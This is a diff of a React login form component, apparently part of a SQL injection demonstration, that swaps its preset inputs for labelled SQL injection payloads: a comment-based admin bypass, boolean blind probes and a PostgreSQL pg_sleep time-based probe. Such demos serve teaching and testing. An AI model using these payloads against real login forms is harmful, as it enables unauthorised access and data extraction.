@@ -2,9 +2,10 @@ import { useState } from 'react'
 
 const PAYLOADS = [
   { label: "Normal login", username: "alice", password: "Alice!pass1" },
-  { label: "Bypass: admin' --", username: "admin' --", password: "anything" },
-  { label: "Bypass: OR 1=1", username: "' OR 1=1 --", password: "x" },
-  { label: "Bypass: OR '1'='1'", username: "admin", password: "' OR '1'='1" },
+  { label: "In-band: admin' --", username: "admin' --", password: "anything" },
+  { label: "Blind Boolean: 1=1 (True)", username: "admin' AND 1=1 --", password: "x" },
+  { label: "Blind Boolean: 1=2 (False)", username: "admin' AND 1=2 --", password: "x" },
+  { label: "Blind Time: pg_sleep(3s)", username: "admin' AND (SELECT pg_sleep(3)) IS NULL --", password: "x" },
 ]
 
 export default function LoginForm({ onSubmit, loading }) {
